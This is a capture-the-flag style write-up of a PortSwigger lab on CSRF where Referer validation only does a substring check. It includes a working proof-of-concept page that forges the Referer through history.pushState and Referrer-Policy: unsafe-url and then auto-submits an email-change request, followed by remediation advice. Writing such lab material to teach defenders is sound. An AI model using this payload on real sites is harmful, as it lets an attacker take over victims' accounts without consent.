@@ -1,0 +1,85 @@
+# CSRF with Broken Referer Validation
+
+**Lab:** [CSRF vulnerability where Referer validation depends on the Referer header being present](https://portswigger.net/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-broken)
+**Level:** Practitioner
+**Category:** Cross-Site Request Forgery (CSRF)
+
+## Problem
+
+The lab's email change functionality is vulnerable to CSRF. The application attempts to defend against CSRF by validating the `Referer` header on sensitive requests, but the validation logic is flawed and can be bypassed.
+
+**Vulnerable endpoint:** `POST /my-account/change-email`
+**Credentials:** `wiener:peter`
+
+## Discovery / Exploitation
+
+**Step 1 — Confirm the three CSRF prerequisites are met**
+
+- Relevant action: changing a user's email address
+- Cookie-based session handling: session identified purely via a `session` cookie
+- No unpredictable request parameters: no CSRF token present in the request body
+
+**Step 2 — Identify the defense**
+
+Submitting the "Update email" form and inspecting the request in Burp Proxy shows no CSRF token, but tampering with the request in Repeater reveals the server rejects it when the `Referer` header's domain doesn't match the application's own domain. So Referer validation is the only defense in place.
+
+**Step 3 — Find the flaw in the validation**
+
+Testing in Burp Repeater shows the check isn't a strict match — it only looks for the expected domain *somewhere* in the Referer string:
+
+```
+Referer: https://arbitrary-incorrect-domain.net?YOUR-LAB-ID.web-security-academy.net
+```
+
+This is accepted, even though the actual host is `arbitrary-incorrect-domain.net`. The application is doing a substring check rather than validating the Referer's actual origin.
+
+**Step 4 — Force the browser to send a forged Referer**
+
+A page can't set the `Referer` header directly via JavaScript, but `history.pushState()` can rewrite the page's apparent URL before the form submits. The browser then derives the Referer from that rewritten URL:
+
+```js
+history.pushState("", "", "/?YOUR-LAB-ID.web-security-academy.net")
+```
+
+This appends the lab's domain as a query string onto the exploit server's own origin, producing a Referer that contains the target domain as a substring — satisfying the broken check.
+
+**Step 5 — Defeat Referer-trimming behavior**
+
+Modern browsers strip the query string from the Referer header by default when navigating cross-origin, which would undo step 4. Setting a response header on the exploit server forces the full URL (including the query string) to be sent:
+
+```
+Referrer-Policy: unsafe-url
+```
+
+## Proof of Concept
+
+**Exploit server — Head:**
+```
+Referrer-Policy: unsafe-url
+```
+
+**Exploit server — Body:**
+```html
+<html>
+    <body>
+        <script>history.pushState("", "", "/?YOUR-LAB-ID.web-security-academy.net")</script>
+        <form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email" method="POST">
+            <input type="hidden" name="email" value="pwned@test.ca">
+        </form>
+        <script>document.forms[0].submit()</script>
+    </body>
+</html>
+```
+
+Hosting this on the exploit server and delivering it to the victim causes their browser to:
+1. Rewrite the apparent page URL to include the lab's domain in the query string.
+2. Auto-submit a hidden POST request to `/my-account/change-email`.
+3. Send a `Referer` header containing the lab domain as a substring, passing the broken validation.
+4. Change the victim's email address without their consent — confirming CSRF.
+
+## Remediation
+
+- Don't rely on the `Referer` header for CSRF protection — it's a request header controlled by the client and can be manipulated, stripped, or spoofed in various ways.
+- Use a properly implemented anti-CSRF token: a unique, unpredictable, per-session (or per-request) value tied server-side to the user's session and validated on every state-changing request.
+- If Referer/Origin checks are used as a defense-in-depth layer, validate the **exact** expected origin (scheme + host + port) rather than checking whether the expected string appears anywhere in the header.
+- Treat a missing Referer header as a failure condition rather than skipping validation, and never accept matches based on substrings or partial domain presence.
